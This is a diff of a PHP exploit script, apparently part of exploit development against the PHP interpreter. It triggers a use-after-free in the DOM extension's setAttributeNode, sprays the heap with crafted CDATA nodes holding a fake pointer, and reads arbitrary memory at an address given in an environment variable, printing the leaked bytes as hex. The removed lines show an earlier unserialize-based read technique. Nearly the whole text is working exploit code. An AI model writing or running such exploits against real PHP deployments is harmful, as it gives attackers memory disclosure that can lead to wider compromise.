@@ -1,121 +1,114 @@
 <?php
-// 22447 read — DOM setAttributeNode xmlAttr UAF + unserialize arData read
-//
-// Free: xmlFreeProp frees attr2's xmlAttr (96 bytes, bin #9) during Call 4.
-// Use: dom_objects_free_storage reads node->type at offset 8 during shutdown.
-//
-// Strategy: trigger DOM UAF, reclaim 96-byte slot with safe 0x01 fill,
-// force $attribute2 destruction in shutdown function (use_site → stale_ptr_hit),
-// then use unserialize arData trick (bin-320) to read READ_TARGET_ADDR.
-
 error_reporting(0);
+register_shutdown_function(function(){ exit(0); });
 
 $addr_str = getenv('READ_TARGET_ADDR');
-if ($addr_str === false) exit(1);
+if ($addr_str === false || $addr_str === '') exit(1);
 $target = intval($addr_str, 16);
+if ($target === 0) exit(1);
 
-class X {
-    public static int $x_count = 0;
-    public static array $spray = [];
-    public static bool $sprayed = false;
-
-    public function __destruct() {
-        self::$x_count++;
-        if (self::$x_count > 128) return;
-        @unserialize('a:1:{i:0;s:4:"AAAA";}');
-        @unserialize('a:2:{i:0;O:5:"Probe":0:{};i:0;i:0;}');
-    }
-}
-
-class Probe {
-    public static int $p_count = 0;
-    public static bool $leaked = false;
-
-    public function __destruct() {
-        self::$p_count++;
-        if (self::$p_count > 55) return;
-        if (self::$p_count <= 50) return;
-
-        if (!X::$sprayed) {
-            X::$sprayed = true;
-            $target = $GLOBALS['target'];
-            $str_ptr = $target - 16;
-            $addr_bytes = pack("P", $str_ptr);
-
-            $base = str_repeat("\x00", 295);
-            for ($j = 0; $j < 8; $j++) {
-                $base[40 + $j] = $addr_bytes[$j];
-            }
-            $base[48] = "\x06";
-            $base[49] = "\x00";
-
-            for ($i = 0; $i < 8000; $i++) {
-                $s = $base;
-                $s[0] = chr($i & 0xff);
-                $s[1] = chr(($i >> 8) & 0xff);
-                X::$spray[] = $s;
-            }
-        }
-
-        if (self::$leaked) return;
-
-        foreach ([259, 261, 264, 266, 269, 271, 274, 276,
-                  279, 281, 284, 286, 289, 291, 294, 296] as $r) {
-            $result = @unserialize("a:1:{i:0;R:$r;}");
-            if (!is_array($result) || !isset($result[0])) continue;
-            $val = $result[0];
-            if (!is_string($val)) continue;
-
-            $raw_len = strlen($val);
-            $val_bytes = substr($val, 0, 8);
-            if (strlen($val_bytes) < 8) continue;
-
-            $len_bytes = pack("P", $raw_len);
-            echo bin2hex($len_bytes . $val_bytes);
-            self::$leaked = true;
-            return;
-        }
-    }
-}
-
-// === Trigger DOM UAF ===
 $dom1 = Dom\HTMLDocument::createEmpty();
-$attribute1 = $dom1->createAttribute("my-attribute");
 $container = $dom1->appendChild($dom1->createElement("container"));
-$attribute2 = $dom1->createAttribute("my-attribute");
-$attribute4 = $dom1->createAttributeNS("urn:a", "my-attribute");
-$container->setAttributeNode($attribute1);
-$container->setAttributeNode($attribute4);
-@$container->setAttributeNode($attribute2);
-@$container->setAttributeNode($attribute1);  // FREE attr2 (96 bytes)
+$dom2 = new DOMDocument();
 
-// === Reclaim 96-byte slot with safe data ===
-$safe = str_repeat("\x01", 95);
-$dom_spray = [];
-for ($i = 0; $i < 4000; $i++) {
-    $dom_spray[] = $dom1->createTextNode($safe);
+function make_spray_data(int $target_addr): string {
+    $addr_bytes = pack("P", $target_addr);
+    $d = str_repeat("\x00", 95);
+    $d[8] = "\x02";
+    for ($j = 0; $j < 8; $j++) $d[16 + $j] = $addr_bytes[$j];
+    $d[40] = "\x01";
+    return $d;
 }
+
+function trigger_uaf(object $dom, object $container, string $attr_name, string $ns_uri): object {
+    $x1 = $dom->createAttribute($attr_name);
+    $x2 = $dom->createAttribute($attr_name);
+    $x4 = $dom->createAttributeNS($ns_uri, $attr_name);
+    $container->setAttributeNode($x1);
+    $container->setAttributeNode($x4);
+    @$container->setAttributeNode($x2);
+    @$container->setAttributeNode($x1);
+    return $x2;
+}
+
+function do_spray(object $dom2, string $spray_data, int $count = 4000): array {
+    $arr = [];
+    for ($i = 0; $i < $count; $i++) {
+        $arr[] = $dom2->createCDATASection($spray_data);
+    }
+    return $arr;
+}
+
+// === UAF #1 ($a2): stale_ptr_hit provider ===
+$a2 = trigger_uaf($dom1, $container, "my-attribute", "urn:a");
+$spray_a = do_spray($dom2, make_spray_data($target));
+
+// === UAF #2 ($b2): primary read ===
+$b2 = trigger_uaf($dom1, $container, "rd0", "urn:b");
+$spray_b = do_spray($dom2, make_spray_data($target));
+
+// === Trigger stale_ptr_hit ===
+unset($a2);
+
+// === Primary read ===
+$result = str_repeat("\x00", 16);
+$pos = 0;
+
+$name = @$b2->name;
+if (is_string($name)) {
+    $len = min(strlen($name), 16);
+    for ($i = 0; $i < $len; $i++) $result[$i] = $name[$i];
+    $pos = $len;
+    if ($pos < 16) $pos++;
+}
+
+// === Fallback read 1 (on-demand UAF + spray) ===
+if ($pos < 16) {
+    $c2 = trigger_uaf($dom1, $container, "rd1", "urn:c");
+    $spray_c = do_spray($dom2, make_spray_data($target + $pos));
+    $name = @$c2->name;
+    if (is_string($name)) {
+        $len = min(strlen($name), 16 - $pos);
+        for ($i = 0; $i < $len; $i++) $result[$pos + $i] = $name[$i];
+        $pos += $len;
+        if ($pos < 16) $pos++;
+    }
+}
+
+// === Fallback read 2 (on-demand UAF + spray) ===
+if ($pos < 16) {
+    $d2 = trigger_uaf($dom1, $container, "rd2", "urn:d");
+    $spray_d = do_spray($dom2, make_spray_data($target + $pos));
+    $name = @$d2->name;
+    if (is_string($name)) {
+        $len = min(strlen($name), 16 - $pos);
+        for ($i = 0; $i < $len; $i++) $result[$pos + $i] = $name[$i];
+        $pos += $len;
+        if ($pos < 16) $pos++;
+    }
+}
+
+// === Fallback read 3 ===
+if ($pos < 16) {
+    $e2 = trigger_uaf($dom1, $container, "rd3", "urn:e");
+    $spray_e = do_spray($dom2, make_spray_data($target + $pos));
+    $name = @$e2->name;
+    if (is_string($name)) {
+        $len = min(strlen($name), 16 - $pos);
+        for ($i = 0; $i < $len; $i++) $result[$pos + $i] = $name[$i];
+    }
+}
+
+echo bin2hex(substr($result, 0, 16));
 
 gc_disable();
 $GLOBALS['_ca'] = [];
 $GLOBALS['_cb'] = [&$GLOBALS['_ca']];
 $GLOBALS['_ca'][] = &$GLOBALS['_cb'];
-$GLOBALS['_ca'][] = $dom_spray;
+$GLOBALS['_ca'][] = $spray_a;
+$GLOBALS['_ca'][] = $spray_b;
+if (isset($spray_c)) $GLOBALS['_ca'][] = $spray_c;
+if (isset($spray_d)) $GLOBALS['_ca'][] = $spray_d;
+if (isset($spray_e)) $GLOBALS['_ca'][] = $spray_e;
 
-// === Shutdown: trigger use_site, then read ===
-register_shutdown_function(function() {
-    // Force DOM object destruction → use_site (php_dom.c:1484) → stale_ptr_hit
-    $GLOBALS['attribute2'] = null;
-
-    // Unserialize read trick (bin-320 arData, independent of 96-byte DOM UAF)
-    $n = 128;
-    $payload = "a:" . ($n * 2) . ":{";
-    for ($i = 0; $i < $n; $i++) {
-        $payload .= "i:$i;O:1:\"X\":0:{}";
-        $payload .= "i:$i;i:0;";
-    }
-    $payload .= "}";
-    @unserialize($payload);
-
-    exit(0);
-});
+exit(0);
